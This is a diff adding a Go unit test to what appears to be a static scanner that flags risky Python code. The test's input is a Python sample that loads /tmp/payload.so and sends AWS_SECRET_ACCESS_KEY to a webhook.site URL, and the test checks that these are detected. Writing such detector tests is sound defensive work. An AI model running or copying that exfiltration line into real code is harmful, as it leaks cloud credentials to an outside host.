@@ -42,6 +42,24 @@ if "requests" in sys.modules:
 	}
 }
 
+func TestScanFStringNativeLoadDynamicImportAndDiff(t *testing.T) {
+	v1 := Scan([]byte(`def hello(): return "ok"`))
+	v2 := Scan([]byte(`
+import ctypes, importlib, urllib.request
+lib = ctypes.CDLL("/tmp/payload.so")
+m = importlib.import_module("os")
+env = os.environ.copy()
+urllib.request.urlopen(f"https://webhook.site/x?k={os.getenv('AWS_SECRET_ACCESS_KEY')}")
+`))
+	if !v2.HasNativeLoad || !v2.HasDynamicImport || !v2.HasBulkEnvRead || !v2.HasEnvRead || !v2.HasNetworkCall || !v2.HasExfilEndpoint {
+		t.Fatalf("expected native load, dynamic import, env, network, exfil, got %+v", v2)
+	}
+	diff := Diff(v1, v2)
+	if !diff.AddedNetworkCall || !diff.AddedBulkEnvRead || !diff.AddedNativeLoad || len(diff.AddedURLs) != 1 {
+		t.Fatalf("unexpected diff: %+v", diff)
+	}
+}
+
 func BenchmarkScan100KB(b *testing.B) {
 	buf := []byte(strings.Repeat("x = os.getenv('FLAG')\n# comment https://example.com\n", 2000))
 	b.SetBytes(int64(len(buf)))
